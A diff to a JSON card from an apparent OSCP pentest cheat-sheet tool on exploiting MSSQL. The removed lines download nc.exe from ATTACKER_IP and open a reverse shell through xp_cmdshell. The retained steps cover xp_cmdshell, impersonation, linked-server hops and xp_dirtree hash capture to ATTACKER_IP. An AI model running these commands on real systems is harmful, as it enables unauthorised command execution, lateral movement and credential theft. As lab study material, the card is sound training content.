@@ -5752,30 +5752,40 @@
   "env": "kali",
   "title": "MSSQL exploitation - xp_cmdshell, impersonation and hash capture (1433)",
   "objective": "Turn an MSSQL login into command execution on the host, a captured NetNTLM hash, or a higher-privileged database role.",
-  "description": "MSSQL is the most reliable database foothold on OSCP. Any login is worth testing: find out what you are, then take the route that matches - sysadmin to xp_cmdshell, impersonation up to sa, hash capture with no privilege at all, linked servers across an AD set. And the data itself is loot.",
+  "description": "Log in, check the effective SQL role, then choose the pill that matches the result. A sysadmin can test xp_cmdshell. A lower-privileged login should check impersonation and linked servers, then data and hash capture if permitted.",
   "ports": [
    "1433"
   ],
   "commands": [
    {
     "cmd": "impacket-mssqlclient '<DOMAIN>'/'<USER>':'<PASS>'@$IP -windows-auth",
-    "explanation": "Log in. Drop -windows-auth for a SQL login (sa, a local login). Everything below runs inside this session unless marked Kali"
+    "explanation": "Connect with the Active domain credential. For a SQL login, use the No login route to see the local-auth form. Commands below run at the SQL> prompt unless marked Kali.",
+    "section": "CONNECT",
+    "route": [
+     "Check role",
+     "1 · Sysadmin",
+     "0 · Low privilege"
+    ]
    },
    {
-    "cmd": "SELECT SYSTEM_USER; SELECT IS_SRVROLEMEMBER('sysadmin');",
-    "explanation": "0. Where am I? 1 means sysadmin - go to the xp_cmdshell step. 0 means impersonation or hash capture first"
+    "cmd": "SELECT SYSTEM_USER AS effective_login, ORIGINAL_LOGIN() AS original_login, IS_SRVROLEMEMBER('sysadmin') AS is_sysadmin;",
+    "explanation": "Read is_sysadmin. Pick 1 · Sysadmin for 1, 0 · Low privilege for 0. NULL is inconclusive: verify the login and permissions.",
+    "section": "CLASSIFY",
+    "route": [
+     "Check role",
+     "1 · Sysadmin",
+     "0 · Low privilege"
+    ]
    },
    {
-    "cmd": "enable_xp_cmdshell; xp_cmdshell whoami /priv",
-    "explanation": "1. Sysadmin route. mssqlclient's helper enables xp_cmdshell; the whoami /priv shows the service account - SeImpersonatePrivilege there means a Potato privesc once you have the shell"
-   },
-   {
-    "cmd": "nxc mssql $IP -u users.txt -p pwds.txt --local-auth --continue-on-success",
-    "explanation": "No login yet: spray SQL logins (--local-auth) or domain ones (drop it). nxc mssql ... -x whoami then runs a command without a session"
+    "cmd": "enable_xp_cmdshell",
+    "explanation": "Sysadmin: enable xp_cmdshell in this session only when you need OS command execution. This changes SQL Server configuration.",
+    "section": "COMMAND EXECUTION",
+    "route": "1 · Sysadmin"
    }
   ],
-  "expected": "mssqlclient prints a banner and an SQL> prompt on success, or Login failed for user. enable_xp_cmdshell prints a configuration changed notice. xp_dirtree hangs briefly and your responder prints a captured NetNTLM-v2 hash. enum_impersonate prints a table of logins or nothing.",
-  "interpretation": "A database is also loot: before building a shell, dump any users or credentials tables, because a reused password often beats the whole xp_cmdshell chain. Check what you are before you plan anything: a SELECT on IS_SRVROLEMEMBER for sysadmin returns 1 or 0 and decides your route. With sysadmin, enable xp_cmdshell and you have command execution as the SQL service account, which on lab builds is very often a local administrator or at least a SeImpersonate holder - which hands you straight to a potato privilege escalation. Without sysadmin you have two strong options before you give up. Impersonation is the first: enum_impersonate then EXECUTE AS LOGIN costs nothing and frequently gets you to sa. Hash capture is the second and is the one people forget - xp_dirtree pointed at your own SMB listener makes the service account authenticate to you, and that NetNTLM-v2 hash is crackable offline or relayable, with no database privilege required at all. Start a plain listener before you run it - impacket-smbserver, not Responder with poisoning on, which is prohibited - and remember the UNC path needs doubled backslashes through the shell. If xp_cmdshell is gone rather than merely off, you are not finished: OLE Automation procedures and a SQL Agent job both reach command execution, and the Agent job is the more reliable of the two on a hardened instance because it runs as the Agent service account. Check sp_linkedservers before you leave the host. A linked server runs your query on a different machine under whatever account the link was configured with, which on an AD set is a lateral move that needs no credential of its own and is frequently the intended path.\n\nTwo shortcuts worth knowing before the manual route. mssql_priv with ACTION=privesc walks the impersonation chain to sysadmin for you, and ACTION=rollback puts it back. And nxc -x runs a command straight out, enabling xp_cmdshell itself, which is quicker than an mssqlclient session when all you want is one command. The hand-written statements below still matter when the module is refused or when you need to see exactly what you changed.",
+  "expected": "A successful mssqlclient login gives an SQL> prompt. IS_SRVROLEMEMBER returns 1 for sysadmin, 0 for a non-member, or NULL if SQL cannot determine membership. After impersonation or a linked-server hop, run the role check again. A captured SMB authentication attempt is a lead, not proof that the password is known.",
+  "interpretation": "Start with the observed SQL role, not the account name. If sysadmin is 1, enable xp_cmdshell only when needed, verify the Windows identity and privileges, then follow the Windows privilege escalation card if the service account is not already SYSTEM. If sysadmin is 0, inspect impersonation grants that apply to your login; only switch to a principal you can impersonate, then recheck the role. Review linked servers and the effective login on each one. Read accessible application data for credentials. A UNC path through xp_dirtree may elicit an SMB authentication attempt if the procedure is allowed and the SQL host can reach your listener; a captured NetNTLM response still needs a separate route to become useful. If the role check is NULL, verify access and do not assume either route. Record each result in Evidence and add any credential to Loot.",
   "decision": [
    {
     "set": "done_find",
@@ -5826,57 +5836,139 @@
   "alternatives": [
    {
     "cmd": "EXEC sp_configure 'show advanced options',1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE;",
-    "explanation": "1a. Manual enable, for a client without the helper (sqsh, a web SQLi, a GUI). Then EXEC xp_cmdshell 'whoami'"
+    "explanation": "Fallback if the mssqlclient helper is unavailable; requires server-level permission to change configuration.",
+    "section": "COMMAND EXECUTION",
+    "route": "1 · Sysadmin",
+    "fallback": true,
+    "useWhen": "the helper is unavailable"
    },
    {
-    "cmd": "EXEC xp_cmdshell 'powershell -c \"iwr http://ATTACKER_IP:8081/nc.exe -o %TEMP%\\nc.exe\"';",
-    "explanation": "1b. Pull nc.exe from your ~/evil server (cd ~/evil && python3 -m http.server 8081). Listener up first: sudo rlwrap nc -lvnp 443"
+    "cmd": "xp_cmdshell whoami /priv",
+    "explanation": "Confirm the Windows identity and privileges of the spawned process. Use the Windows privilege escalation card if needed; SeImpersonate alone is a lead, not proof of SYSTEM.",
+    "section": "VERIFY HOST ACCESS",
+    "route": "1 · Sysadmin"
    },
    {
-    "cmd": "EXEC xp_cmdshell '%TEMP%\\nc.exe ATTACKER_IP 443 -e cmd.exe';",
-    "explanation": "1c. The shell, as the SQL service account. Now whoami /priv and the Windows privesc tab"
+    "cmd": "EXEC xp_cmdshell 'whoami /priv';",
+    "explanation": "Fallback SQL form if the mssqlclient xp_cmdshell helper is unavailable.",
+    "section": "VERIFY HOST ACCESS",
+    "route": "1 · Sysadmin",
+    "fallback": true,
+    "useWhen": "the helper is unavailable"
    },
    {
-    "cmd": "SELECT DISTINCT b.name FROM sys.server_permissions a JOIN sys.server_principals b ON a.grantor_principal_id=b.principal_id WHERE a.permission_name='IMPERSONATE';",
-    "explanation": "2. Not sysadmin: who may you EXECUTE AS? (enum_impersonate does the same inside mssqlclient.) sa in the list is one statement from sysadmin"
+    "cmd": "enum_impersonate",
+    "explanation": "List impersonation grants. Check the grantee and target; this helper can show grants for other logins too.",
+    "section": "CHECK IMPERSONATION",
+    "route": "0 · Low privilege"
    },
    {
-    "cmd": "EXECUTE AS LOGIN='sa'; SELECT IS_SRVROLEMEMBER('sysadmin');",
-    "explanation": "2a. Become the listed login, confirm the 1, then back to route 1. nxc -M mssql_priv -o ACTION=privesc walks the chain for you (ACTION=rollback undoes it)"
+    "cmd": "EXECUTE AS LOGIN='<LOGIN>';",
+    "explanation": "Use only a login your current principal may impersonate. Replace <LOGIN> with the observed target. If denied, keep the original context and continue.",
+    "section": "TRY A GRANTED LOGIN",
+    "route": "0 · Low privilege"
+   },
+   {
+    "cmd": "SELECT SYSTEM_USER AS effective_login, IS_SRVROLEMEMBER('sysadmin') AS is_sysadmin;",
+    "explanation": "After a successful context switch, confirm the effective login and role. If the result is 1, choose the Sysadmin pill.",
+    "section": "RECHECK THE ROLE",
+    "route": "0 · Low privilege"
+   },
+   {
+    "cmd": "enum_links",
+    "explanation": "List linked servers and their login mappings. A link is a lead only if this login can use it.",
+    "section": "CHECK LINKED SERVERS",
+    "route": "0 · Low privilege"
+   },
+   {
+    "cmd": "use_link LINKED_SERVER",
+    "explanation": "Replace LINKED_SERVER with a name from enum_links. Then run the role check on that server; use_link .. returns to the previous server.",
+    "section": "TEST A LINK",
+    "route": "0 · Low privilege"
+   },
+   {
+    "cmd": "SELECT SYSTEM_USER AS effective_login, IS_SRVROLEMEMBER('sysadmin') AS is_sysadmin;",
+    "explanation": "Record the login and role on the linked server. A 1 there opens the Sysadmin route on that server.",
+    "section": "RECHECK THE ROLE",
+    "route": "0 · Low privilege"
+   },
+   {
+    "cmd": "enum_db",
+    "explanation": "List databases the current login can see. An application database can hold reusable credentials.",
+    "section": "READ ACCESSIBLE DATA",
+    "route": "0 · Low privilege"
+   },
+   {
+    "cmd": "USE [<DB>]; SELECT TABLE_SCHEMA, TABLE_NAME FROM INFORMATION_SCHEMA.TABLES;",
+    "explanation": "Replace <DB> with a database you can access. Inspect promising tables, then add any found credentials to Loot.",
+    "section": "READ ACCESSIBLE DATA",
+    "route": "0 · Low privilege"
    },
    {
     "cmd": "sudo impacket-smbserver share . -smb2support",
-    "explanation": "3. KALI, no privilege needed: a plain SMB listener to catch the service account's hash. Responder only in analyse mode (-A) on the exam - no poisoning"
+    "explanation": "Kali: start a plain SMB listener before the SQL query. Confirm the target can reach ATTACKER_IP over SMB.",
+    "section": "OPTIONAL HASH CAPTURE",
+    "route": "0 · Low privilege",
+    "fallback": true,
+    "useWhen": "no useful impersonation, linked-server or data lead"
    },
    {
-    "cmd": "EXEC master..xp_dirtree '\\\\ATTACKER_IP\\share',1,1;",
-    "explanation": "3a. Makes the SQL service account authenticate to your listener. Crack with hashcat -m 5600 hash.txt /usr/share/wordlists/rockyou.txt, then spray the password with nxc; relay instead if SMB signing is off"
+    "cmd": "xp_dirtree \\\\ATTACKER_IP\\share",
+    "explanation": "At SQL>: if permitted, request a UNC path to your listener. The service may authenticate and reveal a NetNTLM response; capture alone is not a password.",
+    "section": "OPTIONAL HASH CAPTURE",
+    "route": "0 · Low privilege",
+    "fallback": true
    },
    {
-    "cmd": "EXEC sp_linkedservers; EXEC ('SELECT SYSTEM_USER') AT [<LINKED>]; EXEC ('xp_cmdshell ''whoami''') AT [<LINKED>];",
-    "explanation": "4. AD set: a linked server runs your query on the OTHER box as the account the link was built with - a lateral move with no credential of its own"
+    "cmd": "nxc mssql $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
+    "explanation": "Kali: test a known domain credential against this SQL service. Record accepted or refused; do not infer sysadmin from a plain login.",
+    "section": "TEST A KNOWN CREDENTIAL",
+    "route": "No login"
    },
    {
-    "cmd": "SELECT name FROM master..sysdatabases; USE '<DB>'; SELECT * FROM information_schema.tables;",
-    "explanation": "5. The data is loot too. Find the app database, then SELECT * from any users / credentials / config table - a reused password often beats the whole xp_cmdshell chain"
+    "cmd": "nxc mssql $IP -u '<USER>' -p '<PASS>' --local-auth",
+    "explanation": "Kali: use this form only for a SQL-local login. If accepted, select Check role and connect with mssqlclient without -windows-auth.",
+    "section": "TEST A SQL LOGIN",
+    "route": "No login"
    },
    {
-    "cmd": "EXEC sp_configure 'Ole Automation Procedures', 1; RECONFIGURE;",
-    "explanation": "When xp_cmdshell is removed rather than disabled. sp_OACreate on WScript.Shell then runs your command"
-   },
-   {
-    "cmd": "USE msdb; EXEC dbo.sp_add_job @job_name='upd'; EXEC dbo.sp_add_jobstep @job_name='upd', @step_name='s', @subsystem='CmdExec', @command='<CMD>'; EXEC dbo.sp_add_jobserver @job_name='upd'; EXEC dbo.sp_start_job @job_name='upd';",
-    "explanation": "A SQL Agent job runs as the Agent service account, often sa. The most reliable route on a locked-down instance"
+    "cmd": "impacket-mssqlclient '<USER>':'<PASS>'@$IP",
+    "explanation": "After a SQL-local login succeeds, connect without -windows-auth. Then choose Check role and run the role query.",
+    "section": "CONNECT WITH SQL AUTH",
+    "route": "No login"
    }
   ],
   "links": [
    {
     "label": "HackTricks - 1433 MSSQL",
     "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-mssql-microsoft-sql-server/index.html"
+   },
+   {
+    "label": "Microsoft - IS_SRVROLEMEMBER",
+    "url": "https://learn.microsoft.com/en-us/sql/t-sql/functions/is-srvrolemember-transact-sql"
+   },
+   {
+    "label": "Microsoft - EXECUTE AS permissions",
+    "url": "https://learn.microsoft.com/en-us/sql/t-sql/statements/execute-as-transact-sql"
+   },
+   {
+    "label": "Microsoft - xp_cmdshell permissions",
+    "url": "https://learn.microsoft.com/en-us/sql/relational-databases/system-stored-procedures/xp-cmdshell-transact-sql"
    }
   ],
   "priority": 20,
-  "workflow": true
+  "workflow": true,
+  "pickerLabel": "SQL access observed",
+  "pickerAll": "All routes",
+  "pickerDefault": "Check role",
+  "pickerLocalOnly": true,
+  "pickerNote": "IS_SRVROLEMEMBER: 1 = Sysadmin; 0 = Low privilege; NULL = verify the login and permissions. Select the observed result.",
+  "routeOrder": [
+   "Check role",
+   "1 · Sysadmin",
+   "0 · Low privilege",
+   "No login"
+  ]
  },
  {
   "id": "v6-exp-oracle",
